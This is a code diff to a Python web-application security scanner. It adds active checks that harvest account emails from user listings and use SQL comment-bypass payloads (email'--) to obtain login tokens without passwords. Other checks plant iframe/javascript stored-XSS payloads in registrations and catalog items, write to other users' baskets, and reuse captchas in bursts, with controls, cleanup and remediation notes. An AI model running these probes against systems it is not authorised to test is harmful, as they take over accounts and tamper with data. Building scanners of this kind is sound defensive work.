@@ -715,15 +715,25 @@ class AuthFlowScanner(BaseScanner):
 
             await guarded("mass_assignment", self._check_mass_assignment(
                 session, register, login, profile, endpoints, token_a))
+            await guarded("registration_validation",
+                          self._check_registration_validation(
+                              session, register, login, endpoints,
+                              ident_a))
             if ident_a and ident_b:
                 await guarded("basket_bola", self._check_basket_bola(
                     session, endpoints, ident_a, ident_b))
+                await guarded("basket_manipulate",
+                              self._check_basket_manipulate(
+                                  session, endpoints, ident_a, ident_b))
                 await guarded("captcha_feedback",
                               self._check_captcha_feedback(
                                   session, endpoints, ident_a, ident_b))
             if ident_a:
                 await guarded("catalog_tamper", self._check_catalog_tamper(
                     session, endpoints, ident_a))
+                await guarded("catalog_create_xss",
+                              self._check_catalog_create_xss(
+                                  session, endpoints, ident_a))
             if ident_a:
                 await guarded("two_factor", self._check_two_factor(
                     session, endpoints, login, ident_a))
@@ -738,8 +748,8 @@ class AuthFlowScanner(BaseScanner):
                     session, endpoints, login, ident_a))
             await guarded("templated_sqli", self._check_templated_sqli(
                 session, endpoints, token_a))
-            await guarded("login_sqli",
-                          self._check_login_sqli(session, login))
+            await guarded("login_sqli", self._check_login_sqli(
+                session, login, endpoints, token_a))
             if token_a and token_b and token_a != token_b:
                 await guarded("object_bola", self._check_object_bola(
                     session, endpoints, ident_a, token_a, token_b))
@@ -932,14 +942,23 @@ class AuthFlowScanner(BaseScanner):
             ))
             return  # one templated SQLi proof is enough
 
-    async def _check_login_sqli(self, session, login: _Endpoint) -> None:
-        """Auth-bypass differential on the login endpoint itself."""
+    async def _check_login_sqli(self, session, login: _Endpoint,
+                                endpoints=None, token_a: str = "") -> None:
+        """Auth-bypass differential on the login endpoint itself.
+
+        Generic true/false shapes first, then targeted comment-bypass
+        per observed account email (harvested from a user-collection
+        read the target itself answers; never guessed). The payload
+        rides in both identity fields: login forms variously key on
+        username or email, and a payload only in the unused field
+        proves nothing.
+        """
         async def attempt(username: str) -> Tuple[int, str]:
             status, _, body = await self._req(
                 session, "POST", login.url, headers=self._anon_headers(),
-                json_body=_auth_payload(login.params, username,
-                                        "Wr-Wrong-" + _secrets.token_hex(4),
-                                        "webripper@example.invalid"))
+                json_body=_auth_payload(
+                    login.params, username,
+                    "Wr-Wrong-" + _secrets.token_hex(4), username))
             return status, body
 
         base_status, base_body = await attempt(
@@ -987,7 +1006,97 @@ class AuthFlowScanner(BaseScanner):
                     "proof_attached": True,
                 },
             ))
+            break
+
+        # Targeted bypass: observed account emails only. A generic
+        # OR-1=1 token proves injectability; a comment-bypass token
+        # for a named account proves targeted takeover of that
+        # account. Cap attempts/findings; controls per success.
+        if not endpoints:
             return
+        emails: List[str] = []
+        for ep in endpoints:
+            segs = [x.lower() for x in ep.path.split("/") if x]
+            # GET listing, or REST sibling: user-collection create
+            # URL often answers GET as the listing.
+            if ep.method not in ("GET", "POST") or "{" in ep.path \
+                    or not segs \
+                    or segs[-1] not in ("users", "accounts", "members",
+                                        "customers"):
+                continue
+            for headers in ({**self._anon_headers(),
+                             **self._bearer(token_a)},
+                            self._anon_headers()):
+                status, _, body = await self._req(
+                    session, "GET", ep.url, headers=headers)
+                if status != 200:
+                    continue
+                for email in re.findall(
+                        r"[A-Za-z0-9._%+-]+@[A-Za-z0-9.-]+\.[A-Za-z]{2,}",
+                        body or ""):
+                    low = email.lower()
+                    if low.endswith("@example.invalid") \
+                            or "webripper" in low or "wr-canary" in low:
+                        continue
+                    if email not in emails:
+                        emails.append(email)
+                if emails:
+                    break
+            if emails:
+                break
+        findings = 0
+        for email in emails[:8]:
+            if findings >= 4:
+                break
+            t_status, t_body = await attempt(email + "'--")
+            if t_status not in (200, 201) or not extract_token(t_body):
+                continue
+            claims = _jwt_claims(extract_token(t_body))
+            claim_email = str(claims.get("email") or "")
+            if claim_email and claim_email.lower() != email.lower():
+                continue  # token for someone else: not targeted proof
+            f_status, f_body = await attempt(email + "' AND '1'='2--")
+            if extract_token(f_body):
+                continue
+            p_status, p_body = await attempt(email)
+            if extract_token(p_body):
+                continue  # wrong password accepted outright: other lane
+            findings += 1
+            self._proof_finding(
+                title=f"Targeted SQLi login (observed account): {login.path}",
+                description=(
+                    f"Login at {login.path} issued a token for the "
+                    f"observed account {email} when the identity field "
+                    "carried a SQL comment terminator and a wrong "
+                    "password, while the plain account with a wrong "
+                    "password and a false-condition control were "
+                    "denied. Any known account can be taken over "
+                    "without its password."),
+                evidence=(
+                    f"{email} wrong password -> HTTP {p_status} "
+                    "(no token)\n"
+                    f"{email}'-- wrong password -> HTTP {t_status} "
+                    "(token issued"
+                    + (f", claims email={claim_email}" if claim_email
+                       else "") + ")\n"
+                    f"{email}' AND '1'='2-- -> HTTP {f_status} "
+                    "(no token)"),
+                url=login.url,
+                remediation="Use parameterized queries in the login "
+                            "lookup and verify the password hash "
+                            "outside SQL.",
+                cwe="CWE-89", check_id="login_sqli_targeted",
+                validator="login_sqli_targeted_observed_account",
+                request={"method": "POST", "url": login.url,
+                         "observed_account": email,
+                         "payload": "<observed-email>'--"},
+                response={"plain_status": p_status,
+                          "bypass_status": t_status,
+                          "false_status": f_status,
+                          "claims_email_matches": bool(claim_email)},
+                delta="token issued only for comment-bypass payload "
+                      "naming the observed account",
+                severity=Severity.CRITICAL)
 
     # -- proof 2: object BOLA canary -----------------------------------------
     async def _check_object_bola(self, session, endpoints, ident_a,
@@ -1261,6 +1370,537 @@ class AuthFlowScanner(BaseScanner):
             },
         ))
 
+    # -- proof 4b: cross-owner basket/cart write (parent-id tampering) -------
+    async def _check_basket_manipulate(self, session, endpoints,
+                                       ident_a, ident_b) -> None:
+        """Add an item to identity B's basket while authenticated as A.
+
+        Read-BOLA proves disclosure; this proves write-side object
+        authorization is missing on the add-item collection, where
+        the parent basket/cart id is client-supplied. Disposable
+        item only, deleted after read-back; no checkout/order path
+        is touched. A nonexistent-parent control runs first.
+        """
+        cart_a, cart_b = ident_a.get("cart_id"), ident_b.get("cart_id")
+        if cart_a is None or cart_b is None or str(cart_a) == str(cart_b):
+            return
+        add_ep = delete_template = basket_template = catalog_ep = None
+        update_template = None
+        for ep in endpoints:
+            segs = [x.lower() for x in ep.path.split("/") if x]
+            if not segs:
+                continue
+            if ep.method == "POST" and "{" not in ep.path and \
+                    segs[-1] in ("basketitems", "cartitems"):
+                add_ep = add_ep or ep
+            if ep.method == "DELETE" and ep.path.count("{") == 1 and \
+                    any(x in ("basketitems", "cartitems") for x in segs):
+                delete_template = delete_template or ep
+            if ep.method in ("PUT", "PATCH") and \
+                    ep.path.count("{") == 1 and \
+                    any(x in ("basketitems", "cartitems") for x in segs):
+                update_template = update_template or ep
+            if ep.method == "GET" and ep.path.count("{") == 1 and \
+                    any(x in ("basket", "cart") for x in segs):
+                basket_template = basket_template or ep
+            if ep.method == "GET" and "{" not in ep.path and \
+                    any(x in _CATALOG_SEGMENTS for x in segs):
+                catalog_ep = catalog_ep or ep
+        if add_ep is None or basket_template is None or catalog_ep is None:
+            return
+        auth_a = self._auth_headers(ident_a)
+        auth_b = self._auth_headers(ident_b)
+        status, _, body = await self._req(
+            session, "GET", catalog_ep.url, headers=auth_a)
+        items = _record_list(body) if status == 200 else None
+        product_id = next((i.get("id") for i in (items or [])
+                           if isinstance(i, dict)
+                           and i.get("id") is not None), None)
+        if product_id is None:
+            return  # only observed catalog ids are used
+
+        def basket_url(cid):
+            return re.sub(r"\{[^}]+\}", quote(str(cid), safe=""),
+                          basket_template.url, count=1)
+
+        async def delete_item(item_id):
+            if item_id is None or delete_template is None:
+                return 0
+            url = re.sub(r"\{[^}]+\}", quote(str(item_id), safe=""),
+                         delete_template.url, count=1)
+            for headers in (auth_b, auth_a):
+                st, _, _ = await self._req(session, "DELETE", url,
+                                           headers=headers)
+                if st in (200, 201, 204):
+                    return st
+            return st
+
+        def item_id_of(resp_body):
+            try:
+                data = json.loads(resp_body or "{}")
+            except ValueError:
+                return None
+            return _find_key_recursive(data, {"id"})
+
+        variants = (("BasketId", "ProductId"), ("basketId", "productId"),
+                    ("CartId", "ItemId"), ("cartId", "itemId"))
+        # Negative control: nonexistent parent basket.
+        fake_id = str(int(cart_b) + 999999) if str(cart_b).isdigit() \
+            else str(cart_b) + "-wr-nonexistent"
+        fake_status, _, fake_body = await self._req(
+            session, "POST", add_ep.url, headers=auth_a,
+            json_body={variants[0][0]: fake_id,
+                       variants[0][1]: product_id, "quantity": 1})
+        if fake_status in (200, 201):
+            await delete_item(item_id_of(fake_body))
+        for basket_key, product_key in variants:
+            st, _, resp = await self._req(
+                session, "POST", add_ep.url, headers=auth_a,
+                json_body={basket_key: cart_b, product_key: product_id,
+                           "quantity": 1})
+            if st not in (200, 201):
+                continue
+            created_id = item_id_of(resp)
+            get_status, _, get_body = await self._req(
+                session, "GET", basket_url(cart_b), headers=auth_b)
+            persisted = False
+            if get_status == 200:
+                if created_id is not None and re.search(
+                        r'"id"\s*:\s*"?' + re.escape(str(created_id))
+                        + r'"?(?=[,}])', get_body or ""):
+                    persisted = True
+                else:
+                    try:
+                        parsed = json.loads(get_body or "{}")
+                    except ValueError:
+                        parsed = {}
+                    stack = [parsed]
+                    while stack and not persisted:
+                        cur = stack.pop()
+                        if isinstance(cur, dict):
+                            vals = {k.lower(): v for k, v in cur.items()}
+                            if str(vals.get("basketid",
+                                            vals.get("cartid"))) == \
+                                    str(cart_b) and str(
+                                    vals.get("productid",
+                                             vals.get("itemid"))) == \
+                                    str(product_id):
+                                persisted = True
+                            stack.extend(v for v in cur.values()
+                                         if isinstance(v, (dict, list)))
+                        elif isinstance(cur, list):
+                            stack.extend(cur)
+            cleanup_status = await delete_item(created_id)
+            if not persisted:
+                continue
+            self._proof_finding(
+                title=f"Basket manipulation (cross-owner add-item): "
+                      f"{add_ep.path}",
+                description=(
+                    f"Identity A added a catalog item to identity B's "
+                    f"basket via POST {add_ep.path} by supplying B's "
+                    f"basket id in the {basket_key} field; the item "
+                    "was present in B's basket read-back and was "
+                    f"deleted afterwards (cleanup HTTP "
+                    f"{cleanup_status}). Add-item does not authorize "
+                    "basket ownership. No checkout was performed."),
+                evidence=(
+                    f"POST {add_ep.path} as A, {basket_key}=nonexistent "
+                    f"-> HTTP {fake_status}\n"
+                    f"POST {add_ep.path} as A, {basket_key}=B's basket "
+                    f"-> HTTP {st}\n"
+                    f"GET B's basket as B -> HTTP {get_status} "
+                    "(planted item present)\n"
+                    f"DELETE planted item -> HTTP {cleanup_status}"),
+                url=add_ep.url,
+                remediation="Derive the basket from the authenticated "
+                            "session server-side; reject client-supplied "
+                            "parent ids that are not owned by the caller.",
+                cwe="CWE-639", check_id="basket_manipulate_cross_owner",
+                validator="basket_cross_owner_write_readback",
+                request={"method": "POST", "url": add_ep.url,
+                         "identity": "Identity A (non-owner)",
+                         "parent_field": basket_key},
+                response={"fake_parent_status": fake_status,
+                          "cross_status": st,
+                          "readback_status": get_status,
+                          "cleanup_status": cleanup_status},
+                delta="non-owner write persisted in other identity's "
+                      "basket; item deleted after proof")
+            return
+
+        # Phase 2: create may validate the parent basket while the
+        # item-update path does not authorize ownership at all.
+        # B plants a disposable item in its own basket; A updates
+        # its quantity; read-back, restore, delete. REST sibling
+        # inference: a discovered item DELETE template implies the
+        # item PUT template at the same URL when discovery missed it.
+        if update_template is None and delete_template is not None:
+            update_template = _Endpoint("PUT", delete_template.url, [])
+        if update_template is None:
+            return
+        own_status, _, own_body = await self._req(
+            session, "POST", add_ep.url, headers=auth_b,
+            json_body={variants[0][0]: cart_b,
+                       variants[0][1]: product_id, "quantity": 1})
+        if own_status not in (200, 201):
+            return
+        planted_id = item_id_of(own_body)
+        if planted_id is None:
+            return
+        item_url = re.sub(r"\{[^}]+\}",
+                          quote(str(planted_id), safe=""),
+                          update_template.url, count=1)
+        fake_url = re.sub(r"\{[^}]+\}", quote(fake_id, safe=""),
+                          update_template.url, count=1)
+        fake_put_status, _, _ = await self._req(
+            session, update_template.method, fake_url, headers=auth_a,
+            json_body={"quantity": 3})
+        put_status, _, put_body = await self._req(
+            session, update_template.method, item_url, headers=auth_a,
+            json_body={"quantity": 3})
+        get_status, _, get_body = await self._req(
+            session, "GET", basket_url(cart_b), headers=auth_b)
+        persisted = put_status in (200, 201, 204) and (
+            '"quantity":3' in (put_body or "").replace(" ", "")
+            or '"quantity":3' in (get_body or "").replace(" ", ""))
+        # Restore original quantity as owner, then delete the item.
+        restore_status, _, _ = await self._req(
+            session, update_template.method, item_url, headers=auth_b,
+            json_body={"quantity": 1})
+        cleanup_status = await delete_item(planted_id)
+        if not persisted:
+            return
+        self._proof_finding(
+            title=f"Basket manipulation (cross-owner item update): "
+                  f"{update_template.path}",
+            description=(
+                f"Identity A updated the quantity of a disposable "
+                f"item in identity B's basket via "
+                f"{update_template.method} {update_template.path}; "
+                "the change persisted in B's basket read-back. "
+                "Item update does not authorize basket ownership "
+                "(create-side parent validation does not cover it). "
+                f"Quantity was restored (HTTP {restore_status}) and "
+                f"the item deleted (HTTP {cleanup_status}). No "
+                "checkout was performed."),
+            evidence=(
+                f"POST {add_ep.path} as B (own basket) -> HTTP "
+                f"{own_status}\n"
+                f"{update_template.method} nonexistent item as A -> "
+                f"HTTP {fake_put_status}\n"
+                f"{update_template.method} B's item quantity=3 as A "
+                f"-> HTTP {put_status}\n"
+                f"GET B's basket as B -> HTTP {get_status} "
+                "(quantity 3 present)\n"
+                f"restore quantity=1 -> HTTP {restore_status}; "
+                f"DELETE item -> HTTP {cleanup_status}"),
+            url=item_url,
+            remediation="Authorize basket-item ownership server-side "
+                        "on every update/delete; derive the basket "
+                        "from the session, not a client-supplied id.",
+            cwe="CWE-639", check_id="basket_manipulate_cross_owner",
+            validator="basket_cross_owner_update_readback",
+            request={"method": update_template.method,
+                     "url": update_template.url,
+                     "identity": "Identity A (non-owner)"},
+            response={"own_create_status": own_status,
+                      "fake_item_status": fake_put_status,
+                      "cross_update_status": put_status,
+                      "readback_status": get_status,
+                      "restore_status": restore_status,
+                      "cleanup_status": cleanup_status},
+            delta="non-owner quantity update persisted in other "
+                  "identity's basket; restored and deleted")
+
+    # -- proof 5a: registration validation (empty / XSS identity) ------------
+    async def _check_registration_validation(self, session, register,
+                                             login, endpoints,
+                                             ident_a) -> None:
+        """Empty-identity and stored-XSS-in-email registration.
+
+        Both accounts are disposable probe accounts, deleted after
+        proof when a user-delete template is discovered. Empty
+        identity is only claimed when login with the empty identity
+        issues a token or the account appears in a user listing;
+        XSS identity only when the payload persists unencoded in a
+        user listing read-back.
+        """
+        delete_template = users_ep = None
+        for ep in endpoints:
+            segs = [x.lower() for x in ep.path.split("/") if x]
+            if ep.method == "DELETE" and ep.path.count("{") == 1 and \
+                    any(x in ("users", "accounts", "members",
+                               "customers") for x in segs):
+                delete_template = delete_template or ep
+            if ep.method == "GET" and "{" not in ep.path and segs and \
+                    segs[-1] in ("users", "accounts", "members",
+                                 "customers"):
+                users_ep = users_ep or ep
+        auth_a = self._auth_headers(ident_a) if ident_a else \
+            self._anon_headers()
+
+        async def list_users():
+            # REST sibling inference: the register collection URL
+            # often answers GET as the user listing.
+            urls = [users_ep.url] if users_ep is not None else []
+            if register.url not in urls:
+                urls.append(register.url)
+            for url in urls:
+                for headers in (auth_a, self._anon_headers()):
+                    st, _, body = await self._req(
+                        session, "GET", url, headers=headers)
+                    if st == 200 and _record_list(body):
+                        return st, body
+            return 0, ""
+
+        async def delete_user(user_id, token=""):
+            if user_id is None or delete_template is None:
+                return 0
+            url = re.sub(r"\{[^}]+\}", quote(str(user_id), safe=""),
+                         delete_template.url, count=1)
+            last = 0
+            for headers in ({**self._anon_headers(),
+                             **self._bearer(token)} if token else None,
+                            auth_a):
+                if headers is None:
+                    continue
+                last, _, _ = await self._req(session, "DELETE", url,
+                                             headers=headers)
+                if last in (200, 201, 204):
+                    return last
+            return last
+
+        def created_id(resp_body):
+            try:
+                data = json.loads(resp_body or "{}")
+            except ValueError:
+                return None
+            return _find_key_recursive(data, {"id"})
+
+        # (a) Empty identity.
+        payload = _auth_payload(register.params, "", "", "")
+        for key in list(payload):
+            payload[key] = ""
+        payload.update({"email": "", "username": "", "password": "",
+                        "passwordRepeat": ""})
+        st, _, resp = await self._req(
+            session, "POST", register.url, headers=self._anon_headers(),
+            json_body=payload)
+        # Some apps return a validation error after persisting the
+        # row; the account's existence (empty login / listing) is
+        # the proof, not the register status.
+        empty_token, _ = await self._login_full(
+            session, login, "", "", "")
+        uid = created_id(resp) if st in (200, 201, 204) else None
+        listed = False
+        if uid is None or not empty_token:
+            _, listing = await list_users()
+            for rec in (_record_list(listing) or []):
+                if isinstance(rec, dict) and \
+                        str(rec.get("email") or "") == "" and \
+                        rec.get("id") is not None:
+                    uid = uid if uid is not None else rec["id"]
+                    listed = True
+        if empty_token or listed:
+            cleanup = await delete_user(uid, empty_token)
+            self._proof_finding(
+                title=f"Empty identity registration accepted: "
+                      f"{register.path}",
+                description=(
+                    f"POST {register.path} created an account with "
+                    "an empty email/username and empty password; "
+                    + ("login with the empty identity issued a "
+                       "token. " if empty_token else
+                       "the empty-email account appears in the "
+                       "user listing. ")
+                    + "Server-side registration validation is "
+                      "missing (client-side checks only). The "
+                      f"probe account was deleted afterwards "
+                      f"(cleanup HTTP {cleanup})."),
+                evidence=(
+                    f"POST {register.path} empty identity -> "
+                    f"HTTP {st}\n"
+                    f"login empty identity -> "
+                    f"{'token issued' if empty_token else 'no token'}"
+                    f"\nDELETE probe account -> HTTP {cleanup}"),
+                url=register.url,
+                remediation="Validate identity fields server-side: "
+                            "non-empty, well-formed email and a "
+                            "minimum password policy.",
+                cwe="CWE-20", check_id="registration_empty_identity",
+                validator="empty_registration_login_or_listing",
+                request={"method": "POST", "url": register.url,
+                         "identity": "empty"},
+                response={"register_status": st,
+                          "empty_login_token": bool(empty_token),
+                          "listed": listed,
+                          "cleanup_status": cleanup},
+                delta="empty-identity account created and usable/"
+                      "listed; deleted after proof",
+                severity=Severity.MEDIUM)
+
+        # (b) Stored-XSS payload in the email identity field.
+        canary = _secrets.token_hex(5)
+        payload_email = ('<iframe src="javascript:alert(`xss`)">'
+                         f"wr{canary}@example.invalid")
+        password = "Wr-Xss-" + _secrets.token_hex(6) + "!9"
+        payload = _auth_payload(register.params, f"wr{canary}",
+                                password, payload_email)
+        payload["email"] = payload_email
+        st, _, resp = await self._req(
+            session, "POST", register.url, headers=self._anon_headers(),
+            json_body=payload)
+        if st not in (200, 201, 204):
+            return
+        uid = created_id(resp)
+        list_status, listing = await list_users()
+        # JSON transport escapes the payload's quotes; compare the
+        # parsed record (and canary+tag presence) instead of raw text.
+        persisted = canary in (listing or "") and \
+            "<iframe" in (listing or "")
+        for rec in (_record_list(listing) or []):
+            if isinstance(rec, dict) and \
+                    str(rec.get("email") or "") == payload_email:
+                persisted = True
+                uid = uid if uid is not None else rec.get("id")
+        if uid is None and persisted:
+            for rec in (_record_list(listing) or []):
+                if isinstance(rec, dict) and \
+                        str(rec.get("email") or "") == payload_email:
+                    uid = rec.get("id")
+        if not persisted:
+            # No listing read-back: login response carrying the raw
+            # payload is weaker; do not claim stored XSS on it.
+            await delete_user(uid)
+            return
+        cleanup = await delete_user(uid)
+        self._proof_finding(
+            title=f"Stored XSS via registration email field: "
+                  f"{register.path}",
+            description=(
+                f"POST {register.path} accepted an email identity "
+                "carrying an iframe/javascript XSS payload, and the "
+                "user listing read-back contains the payload "
+                "unencoded, so any view rendering account emails "
+                "without encoding executes it. The probe account "
+                f"was deleted afterwards (cleanup HTTP {cleanup})."),
+            evidence=(
+                f"POST {register.path} XSS-payload email -> HTTP {st}\n"
+                f"GET user listing -> HTTP {list_status} "
+                "(payload present unencoded)\n"
+                f"DELETE probe account -> HTTP {cleanup}"),
+            url=register.url,
+            remediation="Validate email format server-side and "
+                        "contextually encode account fields on render.",
+            cwe="CWE-79", check_id="registration_stored_xss_email",
+            validator="xss_email_persisted_unencoded",
+            request={"method": "POST", "url": register.url,
+                     "field": "email"},
+            response={"register_status": st,
+                      "listing_status": list_status,
+                      "cleanup_status": cleanup},
+            delta="XSS payload persisted unencoded in account email; "
+                  "account deleted after proof")
+
+    # -- proof 5b: low-privilege catalog create with stored XSS --------------
+    async def _check_catalog_create_xss(self, session, endpoints,
+                                        ident_a) -> None:
+        """Create a disposable catalog item as a customer.
+
+        Function-level authorization missing on catalog create is
+        itself the finding; an iframe/javascript payload in the
+        description read back unencoded adds stored XSS. Item is
+        deleted after proof (cleanup status reported honestly).
+        """
+        from .business import _is_privileged
+        claims = {str(k).lower(): v for k, v in
+                  (ident_a.get("claims") or {}).items()}
+        if _is_privileged(claims):
+            return
+        create_ep = list_ep = delete_template = None
+        for ep in endpoints:
+            segs = [x.lower() for x in ep.path.split("/") if x]
+            if not any(x in _CATALOG_SEGMENTS for x in segs):
+                continue
+            if ep.method == "POST" and "{" not in ep.path:
+                create_ep = create_ep or ep
+            if ep.method == "GET" and "{" not in ep.path:
+                list_ep = list_ep or ep
+            if ep.method == "DELETE" and ep.path.count("{") == 1:
+                delete_template = delete_template or ep
+        if list_ep is None:
+            return
+        if create_ep is None:
+            # REST sibling inference: catalog collection read implies
+            # collection create at the same URL when undiscovered.
+            create_ep = _Endpoint("POST", list_ep.url, [])
+        auth = self._auth_headers(ident_a)
+        canary = "wr-canary-" + _secrets.token_hex(6)
+        description = ('<iframe src="javascript:alert(`xss`)">'
+                       f"<!--{canary}-->")
+        created_id = None
+        create_status = 0
+        for payload in ({"name": canary, "description": description,
+                         "price": 0.01},
+                        {"name": canary, "description": description,
+                         "price": 0.01, "image": f"{canary}.jpg"}):
+            create_status, _, resp = await self._req(
+                session, "POST", create_ep.url, headers=auth,
+                json_body=payload)
+            if create_status in (200, 201):
+                try:
+                    created_id = _find_key_recursive(
+                        json.loads(resp or "{}"), {"id"})
+                except ValueError:
+                    created_id = None
+                break
+        if create_status not in (200, 201):
+            return
+        get_status, _, get_body = await self._req(
+            session, "GET", list_ep.url, headers=self._anon_headers())
+        persisted = get_status == 200 and canary in (get_body or "") \
+            and "<iframe" in (get_body or "")
+        cleanup_status = 0
+        if created_id is not None and delete_template is not None:
+            url = re.sub(r"\{[^}]+\}", quote(str(created_id), safe=""),
+                         delete_template.url, count=1)
+            cleanup_status, _, _ = await self._req(
+                session, "DELETE", url, headers=auth)
+        if not persisted:
+            return
+        self._proof_finding(
+            title=f"Low-privilege catalog create with stored XSS "
+                  f"description: {create_ep.path}",
+            description=(
+                f"A disposable non-privileged account created a "
+                f"catalog item via POST {create_ep.path} whose "
+                "description carries an iframe/javascript XSS "
+                "payload; the anonymous catalog read-back contains "
+                "the payload unencoded. Catalog creation lacks "
+                "function-level authorization and description "
+                "encoding. The disposable item was deleted "
+                f"afterwards (cleanup HTTP {cleanup_status})."),
+            evidence=(
+                f"POST {create_ep.path} as customer -> HTTP "
+                f"{create_status}\n"
+                f"GET catalog anonymous -> HTTP {get_status} "
+                "(canary + iframe payload present)\n"
+                f"DELETE disposable item -> HTTP {cleanup_status}"),
+            url=create_ep.url,
+            remediation="Restrict catalog writes to admin roles "
+                        "server-side and encode/sanitize rich-text "
+                        "descriptions on render.",
+            cwe="CWE-862", check_id="catalog_create_stored_xss",
+            validator="catalog_create_readback_cleanup",
+            request={"method": "POST", "url": create_ep.url,
+                     "identity": "disposable customer"},
+            response={"create_status": create_status,
+                      "readback_status": get_status,
+                      "cleanup_status": cleanup_status},
+            delta="customer-created item with XSS description "
+                  "persisted in anonymous read-back")
+
     # -- proof 5: low-privilege catalog tampering ----------------------------
     async def _check_catalog_tamper(self, session, endpoints,
                                     ident_a) -> None:
@@ -1423,8 +2063,9 @@ class AuthFlowScanner(BaseScanner):
                           None)
             return cid, answer
 
-        async def submit(comment, cid, answer, user_id):
-            payload: Dict[str, Any] = {"comment": comment, "rating": 5}
+        async def submit(comment, cid, answer, user_id, rating=5):
+            payload: Dict[str, Any] = {"comment": comment,
+                                       "rating": rating}
             if cid is not None:
                 payload["captchaId"] = cid
                 payload["captcha"] = answer
@@ -1447,6 +2088,26 @@ class AuthFlowScanner(BaseScanner):
             items = data.get("data") if isinstance(data, dict) else data
             return items if isinstance(items, list) else []
 
+        created_canaries: List[str] = []
+
+        async def cleanup_feedback():
+            """Delete disposable canary feedback after proof."""
+            if not created_canaries:
+                return []
+            items = await readback()
+            statuses = []
+            for item in items:
+                if not isinstance(item, dict) or \
+                        str(item.get("comment")) not in created_canaries \
+                        or item.get("id") is None:
+                    continue
+                url = (feedback_ep.url.rstrip("/") + "/"
+                       + quote(str(item["id"]), safe=""))
+                st, _, _ = await self._req(session, "DELETE", url,
+                                           headers=auth_a)
+                statuses.append(st)
+            return statuses
+
         own_id, other_id = ident_a.get("user_id"), ident_b.get("user_id")
         cid, answer = await fresh_captcha()
         if cid is None:
@@ -1454,25 +2115,32 @@ class AuthFlowScanner(BaseScanner):
         disclosed = answer is not None
         # Negative control: wrong answer must be rejected, otherwise
         # acceptance below proves nothing about the captcha.
+        wrong_canary = "wr-canary-wrong-" + _secrets.token_hex(4)
         wrong_status, _ = await submit(
-            "wr-canary-wrong-" + _secrets.token_hex(4), cid,
-            "wr-wrong-answer", own_id)
+            wrong_canary, cid, "wr-wrong-answer", own_id)
         if 200 <= wrong_status < 300:
+            created_canaries.append(wrong_canary)
+            await cleanup_feedback()
             return
+        # Burst reuse: one disclosed solution submitted rapidly many
+        # times. Two reuses prove the captcha is not single-use; a
+        # rapid burst of ten proves there is no anti-automation rate
+        # limit behind it either. Disposable canaries, deleted after.
         reuse_canaries = []
         reuse_statuses = []
         if disclosed:
-            for _ in range(2):
+            for _ in range(10):
                 canary = "wr-canary-" + _secrets.token_hex(6)
                 st, _ = await submit(canary, cid, answer, own_id)
                 reuse_statuses.append(st)
                 if 200 <= st < 300:
                     reuse_canaries.append(canary)
+                    created_canaries.append(canary)
         items = await readback()
         by_comment = {str(i.get("comment")): i for i in items
                       if isinstance(i, dict)}
-        if disclosed and len(reuse_canaries) == 2 and \
-                all(c in by_comment for c in reuse_canaries):
+        persisted_reuse = [c for c in reuse_canaries if c in by_comment]
+        if disclosed and len(persisted_reuse) >= 2:
             self._add_finding(Finding(
                 severity=Severity.MEDIUM, confidence="VERIFIED",
                 category="auth_flow",
@@ -1480,16 +2148,19 @@ class AuthFlowScanner(BaseScanner):
                 description=(
                     f"GET {captcha_ep.path} returns the captcha answer "
                     "in the response body, and the same captcha id + "
-                    f"answer was accepted twice by POST {feedback_ep.path} "
-                    "(both submissions persisted), while a wrong answer "
+                    f"answer was accepted {len(persisted_reuse)} times "
+                    f"in a rapid burst by POST {feedback_ep.path} "
+                    "(submissions persisted), while a wrong answer "
                     f"was rejected (HTTP {wrong_status}). The captcha "
-                    "provides no bot resistance."),
+                    "is neither single-use nor rate-limited and "
+                    "provides no bot resistance. Disposable canary "
+                    "feedback is deleted after the proof."),
                 evidence=(
                     f"GET {captcha_ep.path} -> captchaId + answer disclosed\n"
                     f"POST feedback wrong answer -> HTTP {wrong_status}\n"
-                    f"POST feedback correct answer x2 -> HTTP "
-                    f"{reuse_statuses[0]}, {reuse_statuses[1]} "
-                    "(both canaries in read-back)"),
+                    f"POST feedback same captcha burst x10 -> HTTP "
+                    f"{reuse_statuses} "
+                    f"({len(persisted_reuse)} canaries in read-back)"),
                 url=captcha_ep.url,
                 remediation="Never return the captcha answer to the "
                             "client; invalidate each captcha after one "
@@ -1505,32 +2176,83 @@ class AuthFlowScanner(BaseScanner):
                         "response": {"wrong_status": wrong_status,
                                      "reuse_statuses": reuse_statuses},
                         "observed_delta": "same disclosed captcha "
-                                          "accepted twice; wrong "
-                                          "answer rejected",
+                                          "accepted repeatedly in a "
+                                          "rapid burst; wrong answer "
+                                          "rejected",
                     },
                     "proof_attached": True,
                 },
             ))
+        # Rating boundary: a 0 rating is below every star-scale
+        # minimum the UI offers; persistence proves the range is
+        # only enforced client-side. Disposable canary, deleted
+        # with the rest after proof.
+        cid_r, answer_r = await fresh_captcha()
+        if cid_r is not None and answer_r is not None:
+            rating_canary = "wr-canary-" + _secrets.token_hex(6)
+            r_status, _ = await submit(rating_canary, cid_r, answer_r,
+                                       own_id, rating=0)
+            if 200 <= r_status < 300:
+                created_canaries.append(rating_canary)
+                items = await readback()
+                record = next((i for i in items if isinstance(i, dict)
+                               and str(i.get("comment"))
+                               == rating_canary), None)
+                if record is not None and \
+                        record.get("rating") in (0, 0.0, "0"):
+                    self._proof_finding(
+                        title=f"Rating boundary not enforced (0-star "
+                              f"feedback persisted): {feedback_ep.path}",
+                        description=(
+                            f"POST {feedback_ep.path} accepted a "
+                            "feedback rating of 0 and the read-back "
+                            "record persists rating 0, below the "
+                            "minimum of the rating scale. The range "
+                            "is enforced only in the client. The "
+                            "disposable canary feedback is deleted "
+                            "after the proof."),
+                        evidence=(
+                            f"POST {feedback_ep.path} rating=0 -> "
+                            f"HTTP {r_status}\n"
+                            "GET feedback read-back -> canary record "
+                            "rating=0"),
+                        url=feedback_ep.url,
+                        remediation="Validate rating range server-side "
+                                    "(e.g. 1-5) on feedback create.",
+                        cwe="CWE-20", check_id="feedback_rating_boundary",
+                        validator="rating_zero_persisted",
+                        request={"method": "POST",
+                                 "url": feedback_ep.url, "rating": 0},
+                        response={"status": r_status,
+                                  "persisted_rating": 0},
+                        delta="below-minimum rating persisted",
+                        severity=Severity.MEDIUM)
         # Forged ownership: fresh captcha, submit as A claiming B's id.
         if own_id is None or other_id is None or str(own_id) == str(other_id):
+            await cleanup_feedback()
             return
         cid2, answer2 = await fresh_captcha()
         if cid2 is None or answer2 is None:
+            await cleanup_feedback()
             return
         canary = "wr-canary-" + _secrets.token_hex(6)
         st, _ = await submit(canary, cid2, answer2, other_id)
         if not (200 <= st < 300):
+            await cleanup_feedback()
